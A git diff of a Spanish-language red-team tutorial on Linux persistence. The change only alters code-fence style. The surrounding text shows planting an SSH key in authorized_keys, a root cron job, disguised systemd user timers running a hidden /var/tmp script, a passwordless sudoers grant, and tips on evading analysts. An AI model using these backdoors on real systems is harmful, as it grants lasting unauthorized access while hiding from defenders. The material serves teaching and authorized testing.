@@ -39,7 +39,7 @@ Es una de las técnicas más limpias y estables en Linux porque aprovecha un ser
 
 Si obtuviste acceso a `root` o a un usuario de servicio con shell válida (`/bin/bash` o `/bin/sh`), puedes generar un par de llaves en tu máquina local y añadir la llave pública al archivo `~/.ssh/authorized_keys` del objetivo.
 
-~~~bash
+```bash
 # Comando (en local): generar un par de llaves ed25519 sin frase de paso para laboratorio
 $ ssh-keygen -t ed25519 -f ./rt_key -C "svc-backup@internal" -N ""
 
@@ -47,7 +47,7 @@ $ ssh-keygen -t ed25519 -f ./rt_key -C "svc-backup@internal" -N ""
 $ mkdir -p ~/.ssh && chmod 700 ~/.ssh
 $ echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI... svc-backup@internal" >> ~/.ssh/authorized_keys
 $ chmod 600 ~/.ssh/authorized_keys
-~~~
+```
 
 **Desglose de permisos y opciones:**
 
@@ -65,14 +65,14 @@ Cuando SSH no es accesible desde tu segmento de red, los mecanismos de ejecució
 
 Puedes revisar o añadir una tarea programada para un usuario específico o en `/etc/cron.d/` si tienes privilegios de `root`.
 
-~~~bash
+```bash
 # Comando: listar las tareas cron actuales del usuario antes de modificar nada
 $ crontab -l 2>/dev/null
 
 # Comando: ejemplo de entrada en /etc/cron.d/ con formato de sistema
 $ echo '*/30 * * * * root /usr/local/bin/health-sync.sh' | tee /etc/cron.d/health-sync > /dev/null
 $ chmod 644 /etc/cron.d/health-sync
-~~~
+```
 
 **Tip de OpSec:** una ejecución cada 30 o 60 minutos genera muchísimo menos ruido de red y menos registros que una tarea ejecutándose cada minuto (`* * * * *`).
 
@@ -80,25 +80,25 @@ $ chmod 644 /etc/cron.d/health-sync
 
 En distribuciones modernas, **`systemd` timers** suelen pasar más desapercibidos que `cron` para analistas que solo revisan `/etc/crontab`. Además, un usuario estándar puede crear **timers a nivel de usuario** en `~/.config/systemd/user/` sin necesitar permisos de `root`.
 
-~~~bash
+```bash
 # Comando: crear el directorio de unidades de usuario
 $ mkdir -p ~/.config/systemd/user/
-~~~
+```
 
 **Ejemplo de archivo `~/.config/systemd/user/cache-check.service`:**
 
-~~~ini
+```ini
 [Unit]
 Description=Periodic cache health check
 
 [Service]
 Type=oneshot
 ExecStart=/bin/bash /var/tmp/.cache-check.sh
-~~~
+```
 
 **Ejemplo de archivo `~/.config/systemd/user/cache-check.timer`:**
 
-~~~ini
+```ini
 [Unit]
 Description=Run cache health check every hour
 
@@ -109,13 +109,13 @@ Persistent=true
 
 [Install]
 WantedBy=timers.target
-~~~
+```
 
-~~~bash
+```bash
 # Comando: habilitar y activar el timer de usuario
 $ systemctl --user daemon-reload
 $ systemctl --user enable --now cache-check.timer
-~~~
+```
 
 **Nota operativa:** para que un timer de usuario se ejecute incluso cuando el usuario no tiene una sesión activa abierta, el sistema requiere tener habilitado *lingering* (`loginctl enable-linger <usuario>`).
 
@@ -135,13 +135,13 @@ En lugar de crear un servicio o una tarea nueva, esta técnica aprovecha **archi
 
 Cuando el alcance del ejercicio lo permite y cuentas con privilegios de `root`, gestionar el acceso a nivel de identidad evita depender de procesos en segundo plano:
 
-~~~bash
+```bash
 # Comando: crear un archivo modular en /etc/sudoers.d/ y validar su sintaxis
 $ echo 'svc-ops ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/90-svc-ops
 $ chmod 440 /etc/sudoers.d/90-svc-ops
 $ visudo -cf /etc/sudoers.d/90-svc-ops
 /etc/sudoers.d/90-svc-ops: parsed OK
-~~~
+```
 
 **Desglose de `visudo -cf`:**
 
